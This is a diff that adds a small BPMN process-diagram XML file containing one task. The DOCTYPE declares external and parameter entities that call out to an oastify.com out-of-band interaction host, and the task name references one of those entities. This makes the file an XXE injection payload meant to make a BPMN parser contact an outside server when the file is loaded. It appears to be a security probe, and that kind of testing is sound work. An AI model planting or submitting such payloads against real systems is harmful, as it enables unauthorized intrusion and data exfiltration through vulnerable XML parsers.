@@ -1,0 +1,6 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE x [<!ENTITY % p SYSTEM "http://bp-pe.xxyf3gy7euw4lrfyue2s30tyxp3gr7fw.oastify.com/bp-pe.dtd"> %p; <!ENTITY e SYSTEM "http://bp-xxe.xxyf3gy7euw4lrfyue2s30tyxp3gr7fw.oastify.com/bp-xxe">]>
+<bpmn:definitions xmlns:bpmn="http://www.omg.org/spec/BPMN/20100524/MODEL" xmlns:bpmndi="http://www.omg.org/spec/BPMN/20100524/DI" xmlns:dc="http://www.omg.org/spec/DD/20100524/DC" id="d1" targetNamespace="http://example.com/gfc">
+  <bpmn:process id="p1" isExecutable="false"><bpmn:task id="t1" name="GFC &e;"/></bpmn:process>
+  <bpmndi:BPMNDiagram id="dg1"><bpmndi:BPMNPlane id="pl1" bpmnElement="p1"><bpmndi:BPMNShape id="t1_di" bpmnElement="t1"><dc:Bounds x="100" y="80" width="160" height="80"/></bpmndi:BPMNShape></bpmndi:BPMNPlane></bpmndi:BPMNDiagram>
+</bpmn:definitions>
